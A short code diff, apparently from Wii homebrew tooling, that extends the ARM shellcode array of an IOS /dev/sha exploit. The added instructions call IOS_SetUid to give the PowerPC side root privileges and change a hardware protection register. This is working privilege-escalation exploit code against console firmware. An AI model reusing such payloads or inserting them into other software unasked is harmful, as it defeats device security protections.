@@ -38,7 +38,15 @@ static u32 arm_payload[] = {
 	// HW_AHBPROT = 0xFFFFFFFF
 	0xE3E05000, // mov r5, #0xFFFFFFFF
 	0xE5845064, // str r5, [r4, #0x64]
-	0xE12FFF1E, // bx lr
+	// also grant PPC root, helps with ISFS perms
+	0xe92d4003, // push {r0-r1, lr}
+	0xe3a0000f, // mov r0, #15 ; PROCESS_ID_PPCIPC
+	0xe3a01000, // mov r1, #0 ; USER_ID_ROOT
+	0xe6000570, // syscall IOS_SetUid
+	0xe8bd4003, // pop {r0-r1, lr}
+	0xe3a05cff, // mov r5, #0xff00
+	0xe5845024, // str r5, [r4, #0x24]
+	0xe12fff1e, // bx lr
 };
 
 int IOS_DevShaExploit(void) {
